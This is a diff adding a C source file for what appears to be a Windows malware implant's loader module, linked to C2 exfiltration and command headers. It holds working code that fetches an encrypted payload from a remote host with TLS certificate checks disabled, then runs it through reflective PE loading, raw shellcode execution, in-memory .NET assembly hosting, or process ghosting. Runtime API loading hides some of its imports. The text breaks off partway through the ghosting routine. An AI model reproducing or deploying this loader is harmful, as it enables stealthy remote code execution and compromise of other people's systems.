@@ -1,0 +1,1443 @@
+#include "mod_loader.h"
+
+#ifdef _WIN32
+
+#include <windows.h>
+#include <winhttp.h>
+#include "winhttp_dynamic.h"
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <oleauto.h>
+/* oleaut32 loaded at runtime — do NOT add pragma comment or link flags */
+typedef SAFEARRAY* (WINAPI *fn_ldr_SafeArrayCreate)(VARTYPE,UINT,SAFEARRAYBOUND*);
+typedef HRESULT    (WINAPI *fn_ldr_SafeArrayAccessData)(SAFEARRAY*,void**);
+typedef HRESULT    (WINAPI *fn_ldr_SafeArrayUnaccessData)(SAFEARRAY*);
+typedef HRESULT    (WINAPI *fn_ldr_SafeArrayDestroy)(SAFEARRAY*);
+typedef HRESULT    (WINAPI *fn_ldr_SafeArrayPutElement)(SAFEARRAY*,LONG*,void*);
+typedef BSTR       (WINAPI *fn_ldr_SysAllocString)(LPCOLESTR);
+typedef void       (WINAPI *fn_ldr_SysFreeString)(BSTR);
+typedef void       (WINAPI *fn_ldr_VariantClear)(VARIANT*);
+typedef void       (WINAPI *fn_ldr_VariantInit)(VARIANT*);
+static HMODULE _g_hOleAut_ldr = NULL;
+static fn_ldr_SafeArrayCreate      _p_ldr_SafeArrayCreate      = NULL;
+static fn_ldr_SafeArrayAccessData  _p_ldr_SafeArrayAccessData  = NULL;
+static fn_ldr_SafeArrayUnaccessData _p_ldr_SafeArrayUnaccessData = NULL;
+static fn_ldr_SafeArrayDestroy     _p_ldr_SafeArrayDestroy     = NULL;
+static fn_ldr_SafeArrayPutElement  _p_ldr_SafeArrayPutElement  = NULL;
+static fn_ldr_SysAllocString       _p_ldr_SysAllocString       = NULL;
+static fn_ldr_SysFreeString        _p_ldr_SysFreeString        = NULL;
+static fn_ldr_VariantClear         _p_ldr_VariantClear         = NULL;
+static fn_ldr_VariantInit          _p_ldr_VariantInit          = NULL;
+static void _ldr_oleaut_load(void) {
+    if (_g_hOleAut_ldr) return;
+    _g_hOleAut_ldr = LoadLibraryA("oleaut32.dll");
+    if (!_g_hOleAut_ldr) return;
+    _p_ldr_SafeArrayCreate      = (fn_ldr_SafeArrayCreate)GetProcAddress(_g_hOleAut_ldr, "SafeArrayCreate");
+    _p_ldr_SafeArrayAccessData  = (fn_ldr_SafeArrayAccessData)GetProcAddress(_g_hOleAut_ldr, "SafeArrayAccessData");
+    _p_ldr_SafeArrayUnaccessData = (fn_ldr_SafeArrayUnaccessData)GetProcAddress(_g_hOleAut_ldr, "SafeArrayUnaccessData");
+    _p_ldr_SafeArrayDestroy     = (fn_ldr_SafeArrayDestroy)GetProcAddress(_g_hOleAut_ldr, "SafeArrayDestroy");
+    _p_ldr_SafeArrayPutElement  = (fn_ldr_SafeArrayPutElement)GetProcAddress(_g_hOleAut_ldr, "SafeArrayPutElement");
+    _p_ldr_SysAllocString       = (fn_ldr_SysAllocString)GetProcAddress(_g_hOleAut_ldr, "SysAllocString");
+    _p_ldr_SysFreeString        = (fn_ldr_SysFreeString)GetProcAddress(_g_hOleAut_ldr, "SysFreeString");
+    _p_ldr_VariantClear         = (fn_ldr_VariantClear)GetProcAddress(_g_hOleAut_ldr, "VariantClear");
+    _p_ldr_VariantInit          = (fn_ldr_VariantInit)GetProcAddress(_g_hOleAut_ldr, "VariantInit");
+}
+#define SafeArrayCreate(vt,d,b)      (_ldr_oleaut_load(), _p_ldr_SafeArrayCreate ? _p_ldr_SafeArrayCreate(vt,d,b) : NULL)
+#define SafeArrayAccessData(sa,p)    (_ldr_oleaut_load(), _p_ldr_SafeArrayAccessData ? _p_ldr_SafeArrayAccessData(sa,p) : E_NOTIMPL)
+#define SafeArrayUnaccessData(sa)    (_ldr_oleaut_load(), _p_ldr_SafeArrayUnaccessData ? _p_ldr_SafeArrayUnaccessData(sa) : E_NOTIMPL)
+#define SafeArrayDestroy(sa)         (_ldr_oleaut_load(), _p_ldr_SafeArrayDestroy ? _p_ldr_SafeArrayDestroy(sa) : E_NOTIMPL)
+#define SafeArrayPutElement(sa,i,v)  (_ldr_oleaut_load(), _p_ldr_SafeArrayPutElement ? _p_ldr_SafeArrayPutElement(sa,i,v) : E_NOTIMPL)
+#define SysAllocString(s)            (_ldr_oleaut_load(), _p_ldr_SysAllocString ? _p_ldr_SysAllocString(s) : NULL)
+#define SysFreeString(b)             (_ldr_oleaut_load(), _p_ldr_SysFreeString ? _p_ldr_SysFreeString(b) : (void)0)
+#define VariantClear(v)              (_ldr_oleaut_load(), _p_ldr_VariantClear ? _p_ldr_VariantClear(v) : (void)0)
+#define VariantInit(v)               (_ldr_oleaut_load(), _p_ldr_VariantInit ? _p_ldr_VariantInit(v) : (void)memset((v),0,sizeof(*(v))))
+#include <tlhelp32.h>
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+#include "mod_bof.h"
+#include "ipc_pipe.h"
+
+/* ── HTTP download (shared by all loaders) ── */
+
+static unsigned char *loader_download(const char *host, int port,
+                                      const char *loader_id, int *out_size) {
+    *out_size = 0;
+
+    char url[512];
+    snprintf(url, sizeof(url), "https://%s:%d/api/loader/fetch/%s",
+             host, port, loader_id);
+
+    wchar_t wurl[512];
+    MultiByteToWideChar(CP_ACP, 0, url, -1, wurl, 512);
+
+    URL_COMPONENTSW uc;
+    wchar_t whost[256], wpath[512];
+    ZeroMemory(&uc, sizeof(uc));
+    uc.dwStructSize     = sizeof(uc);
+    uc.lpszHostName     = whost;
+    uc.dwHostNameLength = 256;
+    uc.lpszUrlPath      = wpath;
+    uc.dwUrlPathLength  = 512;
+    if (!WinHttpCrackUrl(wurl, 0, 0, &uc)) return NULL;
+
+    int use_ssl = (uc.nScheme == INTERNET_SCHEME_HTTPS);
+
+    HINTERNET hSession = WinHttpOpen(L"Mozilla/5.0",
+        WINHTTP_ACCESS_TYPE_DEFAULT_PROXY, NULL, NULL, 0);
+    if (!hSession) return NULL;
+
+    HINTERNET hConnect = WinHttpConnect(hSession, whost, uc.nPort, 0);
+    if (!hConnect) { WinHttpCloseHandle(hSession); return NULL; }
+
+    HINTERNET hReq = WinHttpOpenRequest(hConnect, L"GET", wpath,
+        NULL, WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES,
+        use_ssl ? WINHTTP_FLAG_SECURE : 0);
+    if (!hReq) {
+        WinHttpCloseHandle(hConnect); WinHttpCloseHandle(hSession); return NULL;
+    }
+
+    if (use_ssl) {
+        DWORD flags = SECURITY_FLAG_IGNORE_UNKNOWN_CA |
+                      SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
+                      SECURITY_FLAG_IGNORE_CERT_CN_INVALID |
+                      SECURITY_FLAG_IGNORE_CERT_WRONG_USAGE;
+        WinHttpSetOption(hReq, WINHTTP_OPTION_SECURITY_FLAGS, &flags, sizeof(flags));
+    }
+
+    WinHttpAddRequestHeaders(hReq,
+        L"X-Grevikt-Build: {{ config.http_auth_token | default('') }}\r\n",
+        (DWORD)-1, WINHTTP_ADDREQ_FLAG_ADD);
+
+    if (!WinHttpSendRequest(hReq, NULL, 0, NULL, 0, 0, 0) ||
+        !WinHttpReceiveResponse(hReq, NULL)) {
+        WinHttpCloseHandle(hReq); WinHttpCloseHandle(hConnect);
+        WinHttpCloseHandle(hSession); return NULL;
+    }
+
+    int capacity = 256 * 1024;
+    unsigned char *buf = (unsigned char *)malloc(capacity);
+    if (!buf) {
+        WinHttpCloseHandle(hReq); WinHttpCloseHandle(hConnect);
+        WinHttpCloseHandle(hSession); return NULL;
+    }
+    int total = 0;
+    DWORD n;
+    while (WinHttpReadData(hReq, buf + total, capacity - total, &n) && n > 0) {
+        total += (int)n;
+        if (total + 4096 >= capacity) {
+            capacity *= 2;
+            if (capacity > 8 * 1024 * 1024) break;
+            unsigned char *nb = (unsigned char *)realloc(buf, capacity);
+            if (!nb) { free(buf); buf = NULL; total = 0; break; }
+            buf = nb;
+        }
+    }
+    WinHttpCloseHandle(hReq);
+    WinHttpCloseHandle(hConnect);
+    WinHttpCloseHandle(hSession);
+
+    if (!buf || total == 0) { free(buf); return NULL; }
+
+    int dec_len = 0;
+    unsigned char *dec = seal_decrypt(buf, total, &dec_len);
+    if (dec) {
+        free(buf);
+        *out_size = dec_len;
+        return dec;
+    }
+
+    *out_size = total;
+    return buf;
+}
+
+/* ── Reflective PE loader ── */
+
+static int loader_exec_pe(const unsigned char *pe, int pe_size) {
+    if (pe_size < (int)sizeof(IMAGE_DOS_HEADER)) return -1;
+
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)pe;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) return -1;
+    if (dos->e_lfanew + (int)sizeof(IMAGE_NT_HEADERS) > pe_size) return -1;
+
+    IMAGE_NT_HEADERS *nt = (IMAGE_NT_HEADERS *)(pe + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE) return -1;
+
+    SIZE_T img_size = nt->OptionalHeader.SizeOfImage;
+    void *base = VirtualAlloc((void *)(ULONG_PTR)nt->OptionalHeader.ImageBase,
+                              img_size, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
+    if (!base)
+        base = VirtualAlloc(NULL, img_size, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
+    if (!base) return -1;
+
+    memcpy(base, pe, nt->OptionalHeader.SizeOfHeaders);
+
+    IMAGE_SECTION_HEADER *sec = IMAGE_FIRST_SECTION(nt);
+    for (int i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+        if (sec[i].SizeOfRawData > 0 &&
+            sec[i].PointerToRawData + sec[i].SizeOfRawData <= (DWORD)pe_size) {
+            memcpy((char *)base + sec[i].VirtualAddress,
+                   pe + sec[i].PointerToRawData,
+                   sec[i].SizeOfRawData);
+        }
+    }
+
+    ULONG_PTR delta = (ULONG_PTR)base - nt->OptionalHeader.ImageBase;
+    if (delta != 0) {
+        IMAGE_DATA_DIRECTORY *reldir =
+            &nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC];
+        if (reldir->Size > 0 && reldir->VirtualAddress > 0) {
+            IMAGE_BASE_RELOCATION *rel =
+                (IMAGE_BASE_RELOCATION *)((char *)base + reldir->VirtualAddress);
+            while (rel->VirtualAddress > 0 &&
+                   rel->SizeOfBlock >= sizeof(IMAGE_BASE_RELOCATION)) {
+                int count = (rel->SizeOfBlock - sizeof(IMAGE_BASE_RELOCATION)) / sizeof(WORD);
+                WORD *entries = (WORD *)((char *)rel + sizeof(IMAGE_BASE_RELOCATION));
+                for (int i = 0; i < count; i++) {
+                    int type   = entries[i] >> 12;
+                    int offset = entries[i] & 0xFFF;
+                    void *patch = (char *)base + rel->VirtualAddress + offset;
+                    if (type == IMAGE_REL_BASED_HIGHLOW) {
+                        *(DWORD *)patch += (DWORD)delta;
+                    }
+#ifdef _WIN64
+                    else if (type == IMAGE_REL_BASED_DIR64) {
+                        *(ULONGLONG *)patch += delta;
+                    }
+#endif
+                }
+                rel = (IMAGE_BASE_RELOCATION *)((char *)rel + rel->SizeOfBlock);
+            }
+        }
+    }
+
+    IMAGE_DATA_DIRECTORY *impdir =
+        &nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_IMPORT];
+    if (impdir->Size > 0 && impdir->VirtualAddress > 0) {
+        IMAGE_IMPORT_DESCRIPTOR *imp =
+            (IMAGE_IMPORT_DESCRIPTOR *)((char *)base + impdir->VirtualAddress);
+        while (imp->Name) {
+            const char *dll_name = (const char *)base + imp->Name;
+            HMODULE hDll = LoadLibraryA(dll_name);
+            if (!hDll) { imp++; continue; }
+
+            int is_k32 = (_stricmp(dll_name, "kernel32.dll") == 0);
+
+            IMAGE_THUNK_DATA *thunk =
+                (IMAGE_THUNK_DATA *)((char *)base + imp->FirstThunk);
+            IMAGE_THUNK_DATA *orig = imp->OriginalFirstThunk
+                ? (IMAGE_THUNK_DATA *)((char *)base + imp->OriginalFirstThunk)
+                : thunk;
+
+            while (orig->u1.AddressOfData) {
+                if (IMAGE_SNAP_BY_ORDINAL(orig->u1.Ordinal)) {
+                    thunk->u1.Function = (ULONG_PTR)GetProcAddress(
+                        hDll, MAKEINTRESOURCEA(IMAGE_ORDINAL(orig->u1.Ordinal)));
+                } else {
+                    IMAGE_IMPORT_BY_NAME *ibn =
+                        (IMAGE_IMPORT_BY_NAME *)((char *)base + orig->u1.AddressOfData);
+                    if (is_k32 && strcmp(ibn->Name, "ExitProcess") == 0) {
+                        thunk->u1.Function = (ULONG_PTR)ExitThread;
+                    } else {
+                        thunk->u1.Function = (ULONG_PTR)GetProcAddress(hDll, ibn->Name);
+                    }
+                }
+                thunk++;
+                orig++;
+            }
+            imp++;
+        }
+    }
+
+    for (int i = 0; i < nt->FileHeader.NumberOfSections; i++) {
+        DWORD prot = PAGE_READONLY;
+        DWORD ch = sec[i].Characteristics;
+        int exec  = ch & IMAGE_SCN_MEM_EXECUTE;
+        int write = ch & IMAGE_SCN_MEM_WRITE;
+        if (exec && write)       prot = PAGE_EXECUTE_READWRITE;
+        else if (exec)           prot = PAGE_EXECUTE_READ;
+        else if (write)          prot = PAGE_READWRITE;
+        DWORD old;
+        VirtualProtect((char *)base + sec[i].VirtualAddress,
+                       sec[i].Misc.VirtualSize, prot, &old);
+    }
+
+    IMAGE_DATA_DIRECTORY *tls_dir =
+        &nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_TLS];
+    if (tls_dir->Size > 0 && tls_dir->VirtualAddress > 0) {
+        IMAGE_TLS_DIRECTORY *tls =
+            (IMAGE_TLS_DIRECTORY *)((char *)base + tls_dir->VirtualAddress);
+        PIMAGE_TLS_CALLBACK *cb = (PIMAGE_TLS_CALLBACK *)tls->AddressOfCallBacks;
+        if (cb) {
+            while (*cb) {
+                (*cb)(base, DLL_PROCESS_ATTACH, NULL);
+                cb++;
+            }
+        }
+    }
+
+    BOOL is_dll = (nt->FileHeader.Characteristics & IMAGE_FILE_DLL) != 0;
+    void *entry = (char *)base + nt->OptionalHeader.AddressOfEntryPoint;
+
+    if (is_dll) {
+        typedef BOOL (WINAPI *DllMainFn)(HINSTANCE, DWORD, LPVOID);
+        ((DllMainFn)entry)((HINSTANCE)base, DLL_PROCESS_ATTACH, NULL);
+    } else {
+        HANDLE hThread = CreateThread(NULL, 0,
+            (LPTHREAD_START_ROUTINE)entry, NULL, 0, NULL);
+        if (hThread) {
+            WaitForSingleObject(hThread, 120000);
+            CloseHandle(hThread);
+        }
+    }
+
+    return 0;
+}
+
+/* ── Shellcode loader ── */
+
+typedef struct {
+    void *addr;
+    int   size;
+} sc_thread_ctx_t;
+
+static DWORD WINAPI sc_thread_proc(LPVOID p) {
+    sc_thread_ctx_t *c = (sc_thread_ctx_t *)p;
+    typedef void (*sc_fn_t)(void);
+    ((sc_fn_t)(c->addr))();
+    return 0;
+}
+
+static int loader_exec_shellcode(const unsigned char *data, int size) {
+    if (size <= 0 || size > 4 * 1024 * 1024) return -1;
+
+    void *mem = VirtualAlloc(NULL, size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!mem) return -1;
+
+    memcpy(mem, data, size);
+
+    DWORD old;
+    VirtualProtect(mem, size, PAGE_EXECUTE_READ, &old);
+
+    sc_thread_ctx_t ctx;
+    ctx.addr = mem;
+    ctx.size = size;
+
+    HANDLE hThread = CreateThread(NULL, 0, sc_thread_proc, &ctx, 0, NULL);
+    if (!hThread) {
+        VirtualFree(mem, 0, MEM_RELEASE);
+        return -1;
+    }
+
+    WaitForSingleObject(hThread, 120000);
+    CloseHandle(hThread);
+    return 0;
+}
+
+/* ── .NET CLR hosting (in-memory assembly execution) ── */
+
+static const GUID g_CLSID_CLRMetaHost = {
+    0x9280188d, 0x0e8e, 0x4867,
+    {0xb3, 0x0c, 0x7f, 0xa8, 0x38, 0x84, 0xe8, 0xde}
+};
+static const GUID g_IID_ICLRMetaHost = {
+    0xD332DB9E, 0xB9B3, 0x4125,
+    {0x82, 0x07, 0xA1, 0x48, 0x84, 0xF5, 0x32, 0x16}
+};
+static const GUID g_IID_ICLRRuntimeInfo = {
+    0xBD39D1D2, 0xBA2F, 0x486a,
+    {0x89, 0xB0, 0xB4, 0xB0, 0xCB, 0x46, 0x68, 0x91}
+};
+static const GUID g_CLSID_CorRuntimeHost = {
+    0xcb2f6723, 0xab3a, 0x11d2,
+    {0x9c, 0x40, 0x00, 0xc0, 0x4f, 0xa3, 0x0a, 0x3e}
+};
+static const GUID g_IID_ICorRuntimeHost = {
+    0xcb2f6722, 0xab3a, 0x11d2,
+    {0x9c, 0x40, 0x00, 0xc0, 0x4f, 0xa3, 0x0a, 0x3e}
+};
+static const GUID g_IID_AppDomain = {
+    0x05F696DC, 0x2B29, 0x3663,
+    {0xAD, 0x8B, 0xC4, 0x38, 0x9C, 0xF2, 0xA7, 0x13}
+};
+
+typedef HRESULT (WINAPI *fnCLRCreateInstance)(REFCLSID, REFIID, LPVOID *);
+
+#define CYCALL(obj, idx, ret_t, ...) \
+    ((ret_t (STDMETHODCALLTYPE *)(void *, ##__VA_ARGS__)) \
+     ((*(void ***)(obj))[idx]))
+
+static int loader_exec_dotnet(const unsigned char *data, int size,
+                              const char *args) {
+    HMODULE mscoree = LoadLibraryA("mscoree.dll");
+    if (!mscoree) return -1;
+
+    fnCLRCreateInstance pCreate =
+        (fnCLRCreateInstance)GetProcAddress(mscoree, "CLRCreateInstance");
+    if (!pCreate) return -1;
+
+    void *pMetaHost = NULL;
+    HRESULT hr = pCreate(&g_CLSID_CLRMetaHost, &g_IID_ICLRMetaHost, &pMetaHost);
+    if (FAILED(hr) || !pMetaHost) return -1;
+
+    void *pRuntimeInfo = NULL;
+    hr = CYCALL(pMetaHost, 3, HRESULT, LPCWSTR, REFIID, LPVOID *)
+         (pMetaHost, L"v4.0.30319", &g_IID_ICLRRuntimeInfo, &pRuntimeInfo);
+    if (FAILED(hr) || !pRuntimeInfo) {
+        CYCALL(pMetaHost, 2, ULONG)(pMetaHost);
+        return -1;
+    }
+
+    BOOL loadable = FALSE;
+    CYCALL(pRuntimeInfo, 5, HRESULT, BOOL *)(pRuntimeInfo, &loadable);
+    if (!loadable) {
+        CYCALL(pRuntimeInfo, 2, ULONG)(pRuntimeInfo);
+        CYCALL(pMetaHost, 2, ULONG)(pMetaHost);
+        return -1;
+    }
+
+    void *pRuntimeHost = NULL;
+    hr = CYCALL(pRuntimeInfo, 9, HRESULT, REFCLSID, REFIID, LPVOID *)
+         (pRuntimeInfo, &g_CLSID_CorRuntimeHost, &g_IID_ICorRuntimeHost,
+          &pRuntimeHost);
+    if (FAILED(hr) || !pRuntimeHost) {
+        CYCALL(pRuntimeInfo, 2, ULONG)(pRuntimeInfo);
+        CYCALL(pMetaHost, 2, ULONG)(pMetaHost);
+        return -1;
+    }
+
+    hr = CYCALL(pRuntimeHost, 10, HRESULT)(pRuntimeHost);
+    if (FAILED(hr) && hr != S_FALSE) {
+        CYCALL(pRuntimeHost, 2, ULONG)(pRuntimeHost);
+        CYCALL(pRuntimeInfo, 2, ULONG)(pRuntimeInfo);
+        CYCALL(pMetaHost, 2, ULONG)(pMetaHost);
+        return -1;
+    }
+
+    void *pAppDomainThunk = NULL;
+    hr = CYCALL(pRuntimeHost, 13, HRESULT, void **)
+         (pRuntimeHost, &pAppDomainThunk);
+    if (FAILED(hr) || !pAppDomainThunk) {
+        CYCALL(pRuntimeHost, 2, ULONG)(pRuntimeHost);
+        CYCALL(pRuntimeInfo, 2, ULONG)(pRuntimeInfo);
+        CYCALL(pMetaHost, 2, ULONG)(pMetaHost);
+        return -1;
+    }
+
+    void *pAppDomain = NULL;
+    hr = CYCALL(pAppDomainThunk, 0, HRESULT, REFIID, void **)
+         (pAppDomainThunk, &g_IID_AppDomain, &pAppDomain);
+    CYCALL(pAppDomainThunk, 2, ULONG)(pAppDomainThunk);
+    if (FAILED(hr) || !pAppDomain) {
+        CYCALL(pRuntimeHost, 2, ULONG)(pRuntimeHost);
+        CYCALL(pRuntimeInfo, 2, ULONG)(pRuntimeInfo);
+        CYCALL(pMetaHost, 2, ULONG)(pMetaHost);
+        return -1;
+    }
+
+    SAFEARRAYBOUND bounds = { (ULONG)size, 0 };
+    SAFEARRAY *sa = SafeArrayCreate(VT_UI1, 1, &bounds);
+    if (!sa) {
+        CYCALL(pAppDomain, 2, ULONG)(pAppDomain);
+        CYCALL(pRuntimeHost, 2, ULONG)(pRuntimeHost);
+        CYCALL(pRuntimeInfo, 2, ULONG)(pRuntimeInfo);
+        CYCALL(pMetaHost, 2, ULONG)(pMetaHost);
+        return -1;
+    }
+    void *pData = NULL;
+    SafeArrayAccessData(sa, &pData);
+    memcpy(pData, data, size);
+    SafeArrayUnaccessData(sa);
+
+    /* _AppDomain::Load_3(SAFEARRAY *rawAssembly, _Assembly **result) at vtable 45 */
+    void *pAssembly = NULL;
+    hr = CYCALL(pAppDomain, 45, HRESULT, SAFEARRAY *, void **)
+         (pAppDomain, sa, &pAssembly);
+    SafeArrayDestroy(sa);
+
+    if (FAILED(hr) || !pAssembly) {
+        CYCALL(pAppDomain, 2, ULONG)(pAppDomain);
+        CYCALL(pRuntimeHost, 2, ULONG)(pRuntimeHost);
+        CYCALL(pRuntimeInfo, 2, ULONG)(pRuntimeInfo);
+        CYCALL(pMetaHost, 2, ULONG)(pMetaHost);
+        return -1;
+    }
+
+    /* _Assembly::get_EntryPoint(_MethodInfo **) at vtable 16 */
+    void *pMethodInfo = NULL;
+    hr = CYCALL(pAssembly, 16, HRESULT, void **)(pAssembly, &pMethodInfo);
+
+    int ret = -1;
+    if (SUCCEEDED(hr) && pMethodInfo) {
+        VARIANT vRet;
+        VariantInit(&vRet);
+        VARIANT vObj;
+        VariantInit(&vObj);
+        vObj.vt = VT_EMPTY;
+
+        SAFEARRAY *psaArgs = NULL;
+        if (args && args[0]) {
+            wchar_t wargs[4096];
+            MultiByteToWideChar(CP_ACP, 0, args, -1, wargs, 4096);
+
+            SAFEARRAYBOUND ab = { 1, 0 };
+            SAFEARRAY *innerArr = SafeArrayCreate(VT_BSTR, 1, &ab);
+            BSTR bArg = SysAllocString(wargs);
+            LONG idx = 0;
+            SafeArrayPutElement(innerArr, &idx, bArg);
+            SysFreeString(bArg);
+
+            SAFEARRAYBOUND pb = { 1, 0 };
+            psaArgs = SafeArrayCreate(VT_VARIANT, 1, &pb);
+            VARIANT vInner;
+            VariantInit(&vInner);
+            vInner.vt = VT_ARRAY | VT_BSTR;
+            vInner.parray = innerArr;
+            idx = 0;
+            SafeArrayPutElement(psaArgs, &idx, &vInner);
+        } else {
+            SAFEARRAYBOUND pb = { 0, 0 };
+            psaArgs = SafeArrayCreate(VT_VARIANT, 1, &pb);
+        }
+
+        /* _MethodInfo::Invoke_3(VARIANT obj, SAFEARRAY *params, VARIANT *ret) at vtable 42 */
+        hr = CYCALL(pMethodInfo, 42, HRESULT, VARIANT, SAFEARRAY *, VARIANT *)
+             (pMethodInfo, vObj, psaArgs, &vRet);
+
+        if (psaArgs) SafeArrayDestroy(psaArgs);
+        VariantClear(&vRet);
+        ret = SUCCEEDED(hr) ? 0 : -1;
+
+        CYCALL(pMethodInfo, 2, ULONG)(pMethodInfo);
+    }
+
+    CYCALL(pAssembly, 2, ULONG)(pAssembly);
+    CYCALL(pAppDomain, 2, ULONG)(pAppDomain);
+    CYCALL(pRuntimeHost, 2, ULONG)(pRuntimeHost);
+    CYCALL(pRuntimeInfo, 2, ULONG)(pRuntimeInfo);
+    CYCALL(pMetaHost, 2, ULONG)(pMetaHost);
+
+    return ret;
+}
+
+/* ── Process Ghosting ── */
+
+typedef struct _IO_STATUS_BLOCK_G {
+    union { NTSTATUS Status; PVOID Pointer; };
+    ULONG_PTR Information;
+} IO_STATUS_BLOCK_G;
+
+typedef struct _UNICODE_STRING_G {
+    USHORT Length;
+    USHORT MaximumLength;
+    PWSTR  Buffer;
+} UNICODE_STRING_G;
+
+typedef struct _OBJECT_ATTRIBUTES_G {
+    ULONG           Length;
+    HANDLE          RootDirectory;
+    UNICODE_STRING_G *ObjectName;
+    ULONG           Attributes;
+    PVOID           SecurityDescriptor;
+    PVOID           SecurityQualityOfService;
+} OBJECT_ATTRIBUTES_G;
+
+typedef NTSTATUS (NTAPI *pNtCreateFile_t)(PHANDLE, ACCESS_MASK, PVOID,
+    IO_STATUS_BLOCK_G *, PLARGE_INTEGER, ULONG, ULONG, ULONG, ULONG, PVOID, ULONG);
+typedef NTSTATUS (NTAPI *pNtSetInformationFile_t)(HANDLE, IO_STATUS_BLOCK_G *, PVOID, ULONG, ULONG);
+typedef NTSTATUS (NTAPI *pNtCreateSection_t)(PHANDLE, ACCESS_MASK, PVOID, PLARGE_INTEGER,
+    ULONG, ULONG, HANDLE);
+typedef NTSTATUS (NTAPI *pNtCreateProcessEx_t)(PHANDLE, ACCESS_MASK, PVOID, HANDLE,
+    ULONG, HANDLE, HANDLE, HANDLE, ULONG);
+typedef NTSTATUS (NTAPI *pRtlInitUnicodeString_t)(PVOID, PCWSTR);
+typedef NTSTATUS (NTAPI *pNtQueryInformationProcess_t)(HANDLE, ULONG, PVOID, ULONG, PULONG);
+typedef NTSTATUS (NTAPI *pNtWriteVirtualMemory_t)(HANDLE, PVOID, PVOID, SIZE_T, PSIZE_T);
+typedef NTSTATUS (NTAPI *pNtCreateThreadEx_t)(PHANDLE, ACCESS_MASK, PVOID, HANDLE,
+    PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+
+#ifndef FILE_SUPERSEDE
+#define FILE_SUPERSEDE 0x00000000
+#endif
+#ifndef OBJ_CASE_INSENSITIVE
+#define OBJ_CASE_INSENSITIVE 0x00000040
+#endif
+#ifndef SEC_IMAGE
+#define SEC_IMAGE 0x01000000
+#endif
+#ifndef FileDispositionInformation
+#define FileDispositionInformation 13
+#endif
+
+static int loader_exec_ghost(const unsigned char *pe, int pe_size) {
+    if (pe_size < (int)sizeof(IMAGE_DOS_HEADER)) return -1;
+
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)pe;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) return -1;
+    IMAGE_NT_HEADERS *nt_hdr = (IMAGE_NT_HEADERS *)(pe + dos->e_lfanew);
+    if (nt_hdr->Signature != IMAGE_NT_SIGNATURE) return -1;
+
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNtCreateFile_t NtCreateFile = (pNtCreateFile_t)GetProcAddress(ntdll, "NtCreateFile");
+    pNtSetInformationFile_t NtSetInformationFile = (pNtSetInformationFile_t)GetProcAddress(ntdll, "NtSetInformationFile");
+    pNtCreateSection_t NtCreateSection = (pNtCreateSection_t)GetProcAddress(ntdll, "NtCreateSection");
+    pNtCreateProcessEx_t NtCreateProcessEx = (pNtCreateProcessEx_t)GetProcAddress(ntdll, "NtCreateProcessEx");
+    pRtlInitUnicodeString_t RtlInitUnicodeString = (pRtlInitUnicodeString_t)GetProcAddress(ntdll, "RtlInitUnicodeString");
+    pNtQueryInformationProcess_t NtQueryInformationProcess = (pNtQueryInformationProcess_t)GetProcAddress(ntdll, "NtQueryInformationProcess");
+    pNtWriteVirtualMemory_t NtWriteVirtualMemory = (pNtWriteVirtualMemory_t)GetProcAddress(ntdll, "NtWriteVirtualMemory");
+    pNtCreateThreadEx_t NtCreateThreadEx = (pNtCreateThreadEx_t)GetProcAddress(ntdll, "NtCreateThreadEx");
+
+    if (!NtCreateFile || !NtSetInformationFile || !NtCreateSection ||
+        !NtCreateProcessEx || !RtlInitUnicodeString || !NtQueryInformationProcess ||
+        !NtWriteVirtualMemory || !NtCreateThreadEx)
+        return -1;
+
+    char tmp_path[MAX_PATH];
+    GetTempPathA(MAX_PATH, tmp_path);
+    char tmp_file[MAX_PATH];
+    snprintf(tmp_file, MAX_PATH, "%s%08lx.tmp", tmp_path, GetTickCount());
+
+    wchar_t nt_path[MAX_PATH + 4];
+    wchar_t wtmp[MAX_PATH];
+    MultiByteToWideChar(CP_ACP, 0, tmp_file, -1, wtmp, MAX_PATH);
+    swprintf(nt_path, MAX_PATH + 4, L"\\??\\%s", wtmp);
+
+    UNICODE_STRING_G upath;
+    RtlInitUnicodeString(&upath, nt_path);
+
+    OBJECT_ATTRIBUTES_G oa;
+    memset(&oa, 0, sizeof(oa));
+    oa.Length = sizeof(oa);
+    oa.ObjectName = &upath;
+    oa.Attributes = OBJ_CASE_INSENSITIVE;
+
+    IO_STATUS_BLOCK_G iosb;
+    HANDLE hFile = INVALID_HANDLE_VALUE;
+    NTSTATUS status = NtCreateFile(&hFile,
+        GENERIC_READ | GENERIC_WRITE | DELETE | SYNCHRONIZE,
+        &oa, &iosb, NULL,
+        FILE_ATTRIBUTE_NORMAL, 0,
+        FILE_SUPERSEDE,
+        0x00000020 /* FILE_SYNCHRONOUS_IO_NONALERT */,
+        NULL, 0);
+    if (status != 0 || hFile == INVALID_HANDLE_VALUE) return -1;
+
+    typedef struct { BOOLEAN DeleteFile; } FILE_DISPOSITION_INFO_G;
+    FILE_DISPOSITION_INFO_G disp = { TRUE };
+    IO_STATUS_BLOCK_G iosb2;
+    status = NtSetInformationFile(hFile, &iosb2, &disp, sizeof(disp), FileDispositionInformation);
+    if (status != 0) { CloseHandle(hFile); return -1; }
+
+    DWORD written;
+    WriteFile(hFile, pe, pe_size, &written, NULL);
+
+    HANDLE hSection = NULL;
+    status = NtCreateSection(&hSection, SECTION_ALL_ACCESS, NULL, NULL,
+        PAGE_READONLY, SEC_IMAGE, hFile);
+    CloseHandle(hFile);
+    if (status != 0 || !hSection) return -1;
+
+    HANDLE hProcess = NULL;
+    status = NtCreateProcessEx(&hProcess, PROCESS_ALL_ACCESS, NULL,
